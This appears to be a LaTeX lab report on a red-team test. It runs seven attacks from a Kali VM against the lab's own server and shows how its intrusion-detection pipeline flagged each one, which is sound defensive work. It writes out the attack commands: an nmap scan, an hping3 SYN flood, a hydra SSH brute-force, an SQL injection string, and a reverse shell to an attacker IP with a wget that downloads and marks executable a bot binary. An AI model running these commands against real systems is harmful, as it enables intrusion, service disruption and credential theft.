@@ -1,0 +1,433 @@
+\documentclass[10pt,onecolumn]{IEEEtran}
+\usepackage{graphicx}
+\usepackage{booktabs}
+\usepackage{array}
+\usepackage{amsmath}
+\usepackage{float}
+\usepackage{listings}
+\usepackage{url}
+
+\lstset{basicstyle=\ttfamily\footnotesize,breaklines=true,frame=single}
+
+\begin{document}
+
+\title{Objective 3 Live Network Red-Team Validation: Kali Linux VM Attack Suite and Detection Evidence}
+\author{\IEEEauthorblockN{Cyber Security Research Lab (CSRL)}\\ \IEEEauthorblockA{NITK Surathkal\\Attacker VM: Kali Linux (10.0.2.15 NAT $\rightarrow$ 192.168.0.32) | Target: 192.168.0.21 (\texttt{eno1})}}
+\maketitle
+
+\begin{abstract}
+This report documents live network attacks launched from an external Kali Linux VirtualBox VM against the CSRL Objective 3 core server (192.168.0.21). Across seven scenarios---\texttt{nmap} reconnaissance, \texttt{hping3} TCP/SYN flooding, mutated SQL injection, chemical pH FDI, \texttt{hydra} SSH brute-force, TDS contamination FDI, and mutated reverse-shell backdoor injection---the live pipeline (\texttt{/proc/net/dev}, \texttt{tcpdump} ARP/DNS, Apache Kafka \texttt{city.telemetry.semantic}, Engines A/B/C, Multi-Hash, and Grafana/AuditStore) detected every threat and gated enforcement cleanly.
+\end{abstract}
+
+\begin{IEEEkeywords}
+Kali Linux, Nmap, hping3, Hydra, live NIC intrusion detection, Confidence-Aware Multi-Hash, cross-protocol security, IEEE validation.
+\end{IEEEkeywords}
+
+\section{Kali Attack Summary}
+\begin{table}[H]
+\centering
+\caption{Summary of Live Kali Linux VM Attack Tests}
+\begin{tabular}{@{}clp{2.7cm}p{3.6cm}p{3.4cm}@{}}
+\toprule
+\textbf{\#} & \textbf{Attack Scenario} & \textbf{Kali Tool} & \textbf{Observed Verdict} & \textbf{PEP / Status} \\
+\midrule
+1 & High-Rate Port \& Service Recon & nmap -sT --min-rate 1500 & DOS\_FLOOD / iso\_outlier (risk=1.0) & L2 AWAITING\_L2\_APPROVAL (PASS) \\
+2 & Volumetric TCP/SYN Flood & hping3 -S -p 1883 --flood & DOS\_FLOOD (1,813.91 pkt/s, risk=1.0) & L2 AWAITING\_L2\_APPROVAL (PASS) \\
+3 & SQLi Payload + Multi-Hash & python3-kafka (124B SQLi) & MULTIHASH\_MALFORMED\_INJECTION\_SQLI (sim=0.8721) & L2 AWAITING\_L2\_APPROVAL (PASS) \\
+4 & Chemical pH FDI & python3-kafka (ph=11.9$\rightarrow$12.2) & CRITICAL\_FDI (risk=1.0) & L2 AWAITING\_L2\_APPROVAL (PASS) \\
+5 & SSH Credential Brute Force & hydra -t 8 ssh://192.168.0.21 & DOS\_FLOOD / L2\_DNS\_MITM (risk=1.0) & L2 AWAITING\_L2\_APPROVAL (PASS) \\
+6 & TDS Contamination FDI & python3-kafka (tds=2150$\rightarrow$2800) & CRITICAL\_FDI [TDS\_CONTAMINATION] (1.0) & L2 AWAITING\_L2\_APPROVAL (PASS) \\
+7 & Malware Backdoor Shell + Multi-Hash & python3-kafka (108B shell) & MULTIHASH\_MALWARE\_BACKDOOR\_SHELL (sim=0.6825) & L2 AWAITING\_L2\_APPROVAL (PASS) \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\clearpage
+\section{Kali Attack 1: High-Rate Port \& Service Reconnaissance (Nmap)}
+\noindent\textbf{Execution Context:} Date: 2026-12-11 15:58 IST (10:28-10:29 UTC) | Attacker: Kali VM (10.0.2.15 $\rightarrow$ 192.168.0.32) | Target: 192.168.0.21 (eno1, vGW-3).
+
+\subsection{Kali Tool and Command}
+\begin{lstlisting}
+nmap -sT -Pn --min-rate 1500 -p 1-15000 192.168.0.21
+\end{lstlisting}
+\subsection{Live Detection Evidence (\texttt{objective3\_audit.db})}
+\begin{table}[H]
+\centering
+\caption{Layer-by-Layer Detection for Kali Attack 1: High-Rate Port \& Service Reconnaissance (Nmap)}
+\begin{tabular}{@{}p{3.5cm}p{12.0cm}@{}}
+\toprule
+\textbf{Architecture Layer} & \textbf{Observed Output \& Evidence (\texttt{objective3\_audit.db})} \\
+\midrule
+Layer 1 (Live eno1 NIC) & pkt\_rate = 240.67-337.74 pkt/s, byte\_rate = 295,527.98-410,274.26 B/s (> 250 KB/s), arp\_pkt\_rate = 8.56-9.33 /s. \\
+Layer 2 - Engine A & state = NORMAL (physical telemetry unaffected). \\
+Layer 2 - Engine B & state = DOS\_BURST\_DETECTED, severity = 0.9, triggered\_rules = ["VOLUMETRIC\_DOS\_BURST"]. \\
+Layer 2 - Engine C & iso\_outlier = true across all 3 windows (MITM 0.9366 / MALFORMED\_INJECTION 0.9521 / UNKNOWN\_ZERO\_DAY 0.7665). \\
+Layer 3 (Fusion) & Dual-agent consensus: agreeing\_agents = 2 (["EngineB", "EngineC"]), fused\_verdict = DOS\_FLOOD, fused\_risk = 1.0, chain = CHAIN-vGW-3-0002. \\
+Layer 4-5 (Trust \& PEP) & trust\_score = 0.0, L2, PASSED\_L2\_APPROVAL\_GATE, SDN\_DROP\_BLOCK, AWAITING\_L2\_APPROVAL (0.018-0.022 ms). \\
+Layer 6 (Grafana) & Live rows NIC\_ENO1\_00286-00305 visible in Grafana Layer 4/5 table (source\_id = 192.168.0.21, vGW-3). \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\subsection{Visual Evidence}
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack1_Fig1_1_Nmap_Terminal.jpg}
+\caption{Kali Linux terminal executing nmap -sT -Pn --min-rate 1500 -p 1-15000 192.168.0.21.}
+\label{fig:kali1}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack1_Fig1_2_Grafana_Live.jpg}
+\caption{Live Grafana Dashboard showing NIC\_ENO1\_00286-00287 (DOS\_FLOOD, risk=1, L2, SDN\_DROP\_BLOCK).}
+\label{fig:kali2}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack1_Fig1_3_AuditDB_338.jpg}
+\caption{AuditDB Layer 1-5 JSON proof for NIC\_ENO1\_00338 (id=20164, byte\_rate=299,266 B/s, iso\_outlier=true).}
+\label{fig:kali3}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack1_Fig1_4_AuditDB_336_337.jpg}
+\caption{AuditDB Layer 1-5 JSON proof for NIC\_ENO1\_00337 (id=20161) and NIC\_ENO1\_00336 (id=20158).}
+\label{fig:kali4}
+\end{figure}
+
+\clearpage
+\section{Kali Attack 2: Volumetric TCP/SYN Flood (hping3)}
+\noindent\textbf{Execution Context:} Date: 2026-12-11 16:08-16:10 IST (10:37-10:38 UTC) | Attacker: Kali VM (10.0.2.15 $\rightarrow$ 192.168.0.32) | Target: 192.168.0.21:1883 (eno1, vGW-3).
+
+\subsection{Kali Tool and Command}
+\begin{lstlisting}
+sudo timeout 12s hping3 -S -p 1883 --flood 192.168.0.21   # 53,040 packets transmitted
+\end{lstlisting}
+\subsection{Live Detection Evidence (\texttt{objective3\_audit.db})}
+\begin{table}[H]
+\centering
+\caption{Layer-by-Layer Detection for Kali Attack 2: Volumetric TCP/SYN Flood (hping3)}
+\begin{tabular}{@{}p{3.5cm}p{12.0cm}@{}}
+\toprule
+\textbf{Architecture Layer} & \textbf{Observed Output \& Evidence (\texttt{objective3\_audit.db})} \\
+\midrule
+Layer 1 (Live eno1 NIC) & Peak NIC\_ENO1\_00349 (id=20187): pkt\_rate = 1,813.91 pkt/s, byte\_rate = 467,873.11 B/s, arp\_pkt\_rate = 8.95/s. \\
+Layer 2 - Engine A & state = NORMAL (physical telemetry unaffected). \\
+Layer 2 - Engine B & state = DOS\_BURST\_DETECTED, severity = 0.9, triggered\_rules = ["VOLUMETRIC\_DOS\_BURST"]. \\
+Layer 2 - Engine C & iso\_outlier = true (confidence = 0.9955 - 0.9973). \\
+Layer 3 (Fusion) & Dual-agent consensus: agreeing\_agents = 2 (["EngineB", "EngineC"]), fused\_verdict = DOS\_FLOOD, fused\_risk = 1.0. \\
+Layer 4-5 (Trust \& PEP) & trust\_score = 0.0, L2, PASSED\_L2\_APPROVAL\_GATE, SDN\_DROP\_BLOCK, AWAITING\_L2\_APPROVAL. \\
+Layer 6 (Grafana) & Confirmed rows id = 20185, 20187, 20189 (NIC\_ENO1\_00348-00350) in Grafana Layer 4/5 table. \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\subsection{Visual Evidence}
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack2_Fig2_1_Hping3_Terminal.png}
+\caption{Kali Linux terminal executing sudo timeout 12s hping3 -S -p 1883 --flood 192.168.0.21 (53,040 packets).}
+\label{fig:kali5}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack2_Fig2_2_Grafana_Live.jpg}
+\caption{Live Grafana Dashboard showing NIC\_ENO1\_00348-00350 (DOS\_FLOOD, risk=1, L2, BLOCK).}
+\label{fig:kali6}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack2_Fig2_3_AuditDB_350.jpg}
+\caption{AuditDB Layer 1-5 JSON proof for NIC\_ENO1\_00350 (id=20189).}
+\label{fig:kali7}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack2_Fig2_4_AuditDB_348_349.jpg}
+\caption{AuditDB Layer 1-5 JSON proof for NIC\_ENO1\_00349 (id=20187, pkt\_rate=1,813.91/s) and NIC\_ENO1\_00348 (id=20185).}
+\label{fig:kali8}
+\end{figure}
+
+\clearpage
+\section{Kali Attack 3: SQL Injection Payload + Multi-Hash (MALFORMED\_INJECTION\_SQLI)}
+\noindent\textbf{Execution Context:} Date: 2026-12-11 16:22-16:24 IST (10:52-10:53 UTC) | Attacker: Kali VM (10.0.2.15 $\rightarrow$ 192.168.0.32) | Target: 192.168.0.21:9092 (kali\_sqli\_probe, vGW-3).
+
+\subsection{Kali Tool and Command}
+\begin{lstlisting}
+python3-kafka -> SELECT * FROM users WHERE id='2' OR '1'='1'; DROP TABLE telemetry; -- UNION SELECT username, password FROM admin_credentials
+\end{lstlisting}
+\subsection{Live Detection Evidence (\texttt{objective3\_audit.db})}
+\begin{table}[H]
+\centering
+\caption{Layer-by-Layer Detection for Kali Attack 3: SQL Injection Payload + Multi-Hash (MALFORMED\_INJECTION\_SQLI)}
+\begin{tabular}{@{}p{3.5cm}p{12.0cm}@{}}
+\toprule
+\textbf{Architecture Layer} & \textbf{Observed Output \& Evidence (\texttt{objective3\_audit.db})} \\
+\midrule
+Layer 1 (Kafka + NIC) & Received kali\_sqli\_probe with payload\_sample (124 bytes), val\_ph = 7.1, val\_tds = 420.0. \\
+Layer 2 - Engine A & state = NORMAL (physical chemistry within normal bounds). \\
+Layer 2 - Engine B (Multi-Hash) & triggered\_rules = ["VOLUMETRIC\_DOS\_BURST", "MULTIHASH\_MALFORMED\_INJECTION\_SQLI"]; valid\_hashes = 3 (ctph=0.9016, nilsimsa=0.9375, tlsh\_q=0.7812), fused\_similarity = 0.8721, matched = MALFORMED\_INJECTION\_SQLI. \\
+Layer 2 - Engine C & iso\_outlier = true, is\_anomaly = true (confidence = 0.9729 - 0.9977). \\
+Layer 3-5 (Fusion \& PEP) & fused\_risk = 1.0, trust\_score = 0.0, L2, PASSED\_L2\_APPROVAL\_GATE, SDN\_DROP\_BLOCK, AWAITING\_L2\_APPROVAL. \\
+Layer 6 (Grafana) & Confirmed rows id = 20258, 20263, 20268 (kali\_sqli\_probe) in Grafana Layer 4/5 table. \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\subsection{Visual Evidence}
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack3_Fig3_1_Apt_Kafka.jpg}
+\caption{Installing python3-kafka on Kali Linux.}
+\label{fig:kali9}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack3_Fig3_2_SQLi_Terminal.jpg}
+\caption{Kali Linux terminal transmitting the mutated 124-byte SQLi payload (1/3..3/3).}
+\label{fig:kali10}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack3_Fig3_3_AuditDB_SQLi_Match.jpg}
+\caption{AuditDB JSON proof confirming MULTIHASH\_MALFORMED\_INJECTION\_SQLI (fused\_similarity=0.8721).}
+\label{fig:kali11}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack3_Fig3_4_Grafana_SQLi.jpg}
+\caption{Live Grafana Dashboard showing OBJ12\_kali\_sqli\_probe (L2, SDN\_DROP\_BLOCK, BLOCK).}
+\label{fig:kali12}
+\end{figure}
+
+\clearpage
+\section{Kali Attack 4: Cyber-Physical False Data Injection (CRITICAL\_FDI)}
+\noindent\textbf{Execution Context:} Date: 2026-12-11 16:38-16:39 IST (11:08 UTC) | Attacker: Kali VM (10.0.2.15 $\rightarrow$ 192.168.0.32) | Target: 192.168.0.21:9092 (kali\_fdi\_node, vGW-3).
+
+\subsection{Kali Tool and Command}
+\begin{lstlisting}
+python3-kafka -> city.telemetry.semantic (kali_fdi_node, ph = 11.9 -> 11.4 -> 12.2)
+\end{lstlisting}
+\subsection{Live Detection Evidence (\texttt{objective3\_audit.db})}
+\begin{table}[H]
+\centering
+\caption{Layer-by-Layer Detection for Kali Attack 4: Cyber-Physical False Data Injection (CRITICAL\_FDI)}
+\begin{tabular}{@{}p{3.5cm}p{12.0cm}@{}}
+\toprule
+\textbf{Architecture Layer} & \textbf{Observed Output \& Evidence (\texttt{objective3\_audit.db})} \\
+\midrule
+Layer 1 (Kafka + NIC) & Received kali\_fdi\_node with val\_ph = 12.2, is\_out\_of\_bounds = 1, val\_tds = 420.0. \\
+Layer 2 - Engine A & state = CRITICAL\_FDI, is\_anomaly = true, is\_fault = false, triggered\_rules = ["CRITICAL\_FDI"], recommended\_action = SDN\_DROP. \\
+Layer 2 - Engine B \& C & Engine B DOS\_BURST\_DETECTED (live eno1 308-357 KB/s); Engine C iso\_outlier = true (0.9944 - 0.9996). \\
+Layer 3-5 (Fusion \& PEP) & fused\_verdict = CRITICAL\_FDI, fused\_risk = 1.0, trust\_score = 0.0, L2, PASSED\_L2\_APPROVAL\_GATE, SDN\_DROP\_BLOCK, AWAITING\_L2\_APPROVAL. \\
+Layer 6 (Grafana) & Confirmed rows id = 20496, 20501, 20506 (kali\_fdi\_node) in Grafana Layer 4/5 table. \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\subsection{Visual Evidence}
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack4_Fig4_1_FDI_Terminal.jpg}
+\caption{Kali Linux terminal transmitting spoofed pH FDI sequence (11.9 $\rightarrow$ 11.4 $\rightarrow$ 12.2).}
+\label{fig:kali13}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack4_Fig4_2_Grafana_FDI.jpg}
+\caption{Live Grafana Dashboard showing OBJ12\_kali\_fdi\_node (CRITICAL\_FDI, risk=1, L2, BLOCK).}
+\label{fig:kali14}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack4_Fig4_3_AuditDB_10.jpg}
+\caption{AuditDB Layer 1-5 JSON proof for OBJ12\_kali\_fdi\_node\_00010 (id=20506).}
+\label{fig:kali15}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack4_Fig4_4_AuditDB_8_9.jpg}
+\caption{AuditDB Layer 1-5 JSON proof for OBJ12\_kali\_fdi\_node\_00008 (id=20496) and 00009 (id=20501).}
+\label{fig:kali16}
+\end{figure}
+
+\clearpage
+\section{Kali Attack 5: SSH Credential Brute Force (Hydra)}
+\noindent\textbf{Execution Context:} Date: 2026-12-11 16:50-16:52 IST (11:20 UTC) | Attacker: Kali VM (10.0.2.15 $\rightarrow$ 192.168.0.32) | Target: 192.168.0.21:22 (eno1, vGW-3).
+
+\subsection{Kali Tool and Command}
+\begin{lstlisting}
+printf "p%s\n" {1..40} > /tmp/p && hydra -l test -P /tmp/p -t 8 ssh://192.168.0.21
+\end{lstlisting}
+\subsection{Live Detection Evidence (\texttt{objective3\_audit.db})}
+\begin{table}[H]
+\centering
+\caption{Layer-by-Layer Detection for Kali Attack 5: SSH Credential Brute Force (Hydra)}
+\begin{tabular}{@{}p{3.5cm}p{12.0cm}@{}}
+\toprule
+\textbf{Architecture Layer} & \textbf{Observed Output \& Evidence (\texttt{objective3\_audit.db})} \\
+\midrule
+Layer 1 (Live eno1 NIC) & pkt\_rate = 278.5-473.95 pkt/s, byte\_rate = 325.3-408.6 KB/s, arp\_pkt\_rate = 8.51-10.54/s. \\
+Layer 2 - Engine A & state = NORMAL (physical telemetry unaffected). \\
+Layer 2 - Engine B & 00053: DOS\_BURST\_DETECTED; 00054-00055: L2\_DNS\_MITM\_DETECTED (L2\_ARP\_FLOOD, VOLUMETRIC\_DOS\_BURST, severity=0.9). \\
+Layer 2 - Engine C & iso\_outlier = true, is\_anomaly = true (confidence = 0.9938 - 0.996). \\
+Layer 3-5 (Fusion \& PEP) & fused\_risk = 1.0, trust\_score = 0.0, L2, PASSED\_L2\_APPROVAL\_GATE, SDN\_DROP\_BLOCK, AWAITING\_L2\_APPROVAL. \\
+Layer 6 (Grafana) & Confirmed rows id = 20695, 20700, 20705 (NIC\_ENO1\_00053-00055) in Grafana Layer 4/5 table. \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\subsection{Visual Evidence}
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack5_Fig5_1_Hydra_Terminal.png}
+\caption{Kali Linux Hydra v9.7 executing 40 concurrent SSH login attempts (-t 8) against 192.168.0.21:22.}
+\label{fig:kali17}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack5_Fig5_2_Grafana_Hydra.jpg}
+\caption{Live Grafana Dashboard showing NIC\_ENO1\_00054 (risk=1, L2, BLOCK).}
+\label{fig:kali18}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack5_Fig5_3_AuditDB_55.jpg}
+\caption{AuditDB Layer 1-5 JSON proof for NIC\_ENO1\_00055 (id=20705).}
+\label{fig:kali19}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack5_Fig5_4_AuditDB_53_54.jpg}
+\caption{AuditDB Layer 1-5 JSON proof for NIC\_ENO1\_00054 (id=20700) and NIC\_ENO1\_00053 (id=20695).}
+\label{fig:kali20}
+\end{figure}
+
+\clearpage
+\section{Kali Attack 6: TDS Contamination FDI (TDS\_CONTAMINATION)}
+\noindent\textbf{Execution Context:} Date: 2026-12-11 16:59-17:00 IST (11:29 UTC) | Attacker: Kali VM (10.0.2.15 $\rightarrow$ 192.168.0.32) | Target: 192.168.0.21:9092 (kali\_tds\_node, vGW-3).
+
+\subsection{Kali Tool and Command}
+\begin{lstlisting}
+python3-kafka -> city.telemetry.semantic (kali_tds_node, tds = 2150.0 -> 2450.0 -> 2800.0 ppm, val_ph = 7.3)
+\end{lstlisting}
+\subsection{Live Detection Evidence (\texttt{objective3\_audit.db})}
+\begin{table}[H]
+\centering
+\caption{Layer-by-Layer Detection for Kali Attack 6: TDS Contamination FDI (TDS\_CONTAMINATION)}
+\begin{tabular}{@{}p{3.5cm}p{12.0cm}@{}}
+\toprule
+\textbf{Architecture Layer} & \textbf{Observed Output \& Evidence (\texttt{objective3\_audit.db})} \\
+\midrule
+Layer 1 (Kafka + NIC) & Received kali\_tds\_node with val\_ph = 7.3, val\_tds = 2800.0, is\_out\_of\_bounds = 1. \\
+Layer 2 - Engine A & state = CRITICAL\_FDI, is\_anomaly = true, is\_fault = false, triggered\_rules = ["TDS\_CONTAMINATION"], recommended\_action = SDN\_DROP. \\
+Layer 2 - Engine B \& C & Engine B L2\_DNS\_MITM\_DETECTED; Engine C iso\_outlier = true (0.9942 - 0.9997). \\
+Layer 3-5 (Fusion \& PEP) & fused\_verdict = CRITICAL\_FDI, fused\_risk = 1.0, trust\_score = 0.3 $\rightarrow$ 0.0, L2, PASSED\_L2\_APPROVAL\_GATE, SDN\_DROP\_BLOCK, AWAITING\_L2\_APPROVAL. \\
+Layer 6 (Grafana) & Confirmed rows id = 20822, 20827, 20832 (kali\_tds\_node) in Grafana Layer 4/5 table. \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\subsection{Visual Evidence}
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack6_Fig6_1_TDS_Terminal.png}
+\caption{Kali Linux terminal transmitting spoofed TDS contamination sequence (2150 $\rightarrow$ 2450 $\rightarrow$ 2800 ppm).}
+\label{fig:kali21}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack6_Fig6_2_Grafana_TDS.jpg}
+\caption{Live Grafana Dashboard showing OBJ12\_kali\_tds\_node (CRITICAL\_FDI, risk=1, L2, BLOCK).}
+\label{fig:kali22}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack6_Fig6_3_AuditDB_85.jpg}
+\caption{AuditDB Layer 1-5 JSON proof for OBJ12\_kali\_tds\_node\_00085 (id=20832, TDS\_CONTAMINATION).}
+\label{fig:kali23}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack6_Fig6_4_AuditDB_83_84.jpg}
+\caption{AuditDB Layer 1-5 JSON proof for OBJ12\_kali\_tds\_node\_00083 (id=20822) and 00084 (id=20827).}
+\label{fig:kali24}
+\end{figure}
+
+\clearpage
+\section{Kali Attack 7: Malware Backdoor Shell + Multi-Hash (MALWARE\_BACKDOOR\_SHELL)}
+\noindent\textbf{Execution Context:} Date: 2026-12-11 17:02-17:03 IST (11:32-11:33 UTC) | Attacker: Kali VM (10.0.2.15 $\rightarrow$ 192.168.0.32) | Target: 192.168.0.21:9092 (kali\_backdoor\_node, vGW-3).
+
+\subsection{Kali Tool and Command}
+\begin{lstlisting}
+python3-kafka -> /bin/sh -i >& /dev/tcp/192.168.0.32/4444 0>&1; wget http://192.168.0.32/bot.bin -O /tmp/b && chmod +x /tmp/b
+\end{lstlisting}
+\subsection{Live Detection Evidence (\texttt{objective3\_audit.db})}
+\begin{table}[H]
+\centering
+\caption{Layer-by-Layer Detection for Kali Attack 7: Malware Backdoor Shell + Multi-Hash (MALWARE\_BACKDOOR\_SHELL)}
+\begin{tabular}{@{}p{3.5cm}p{12.0cm}@{}}
+\toprule
+\textbf{Architecture Layer} & \textbf{Observed Output \& Evidence (\texttt{objective3\_audit.db})} \\
+\midrule
+Layer 1 (Kafka + NIC) & Received kali\_backdoor\_node with payload\_sample (108 bytes), val\_ph = 7.1, val\_tds = 420.0. \\
+Layer 2 - Engine A & state = NORMAL (physical chemistry within normal bounds). \\
+Layer 2 - Engine B (Multi-Hash) & triggered\_rules included MULTIHASH\_MALWARE\_BACKDOOR\_SHELL; valid\_hashes = 3 (ctph=0.6161, nilsimsa=0.8281, tlsh\_q=0.5938), fused\_similarity = 0.6825, matched = MALWARE\_BACKDOOR\_SHELL. \\
+Layer 2 - Engine C & iso\_outlier = true, is\_anomaly = true (confidence = 0.9742 - 0.9796). \\
+Layer 3-5 (Fusion \& PEP) & fused\_risk = 1.0, trust\_score = 0.65 $\rightarrow$ 0.30 $\rightarrow$ 0.0, L2, PASSED\_L2\_APPROVAL\_GATE, SDN\_DROP\_BLOCK, AWAITING\_L2\_APPROVAL. \\
+Layer 6 (Grafana) & Confirmed rows id = 20877, 20883, 20889 (kali\_backdoor\_node) in Grafana Layer 4/5 table. \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\subsection{Visual Evidence}
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack7_Fig7_1_Backdoor_Terminal.png}
+\caption{Kali Linux terminal transmitting the mutated 108-byte reverse-shell payload (1/3..3/3).}
+\label{fig:kali25}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack7_Fig7_2_Grafana_Backdoor.jpg}
+\caption{Live Grafana Dashboard showing OBJ12\_kali\_backdoor\_node (risk=1, L2, BLOCK).}
+\label{fig:kali26}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack7_Fig7_3_AuditDB_96.jpg}
+\caption{AuditDB Layer 1-5 JSON proof for OBJ12\_kali\_backdoor\_node\_00096 (id=20889).}
+\label{fig:kali27}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.92\textwidth]{kali_evidence_images/Kali_Attack7_Fig7_4_AuditDB_94_95.jpg}
+\caption{AuditDB JSON proof for 00094 (id=20877) and 00095 (id=20883, MALWARE\_BACKDOOR\_SHELL, sim=0.6825).}
+\label{fig:kali28}
+\end{figure}
+
+\section{Conclusion}
+All seven live Kali Linux VM attack scenarios were detected in real time by the deployed Objective 3 architecture on 192.168.0.21. Live NIC capture caught \texttt{nmap} and \texttt{hping3} volumetric bursts (peaking at 1,813.91 pkt/s) as well as \texttt{hydra} SSH brute-force traffic; Engine A caught both pH and TDS contamination FDI (\texttt{TDS\_CONTAMINATION}); and Confidence-Aware Multi-Hash matched mutated 124-byte SQLi (\texttt{sim=0.8721}) and 108-byte reverse-shell backdoor (\texttt{sim=0.6825}) payloads across all three fuzzy hashes (\texttt{CTPH}, \texttt{Nilsimsa}, \texttt{TLSH\_Q}).
+
+\end{document}
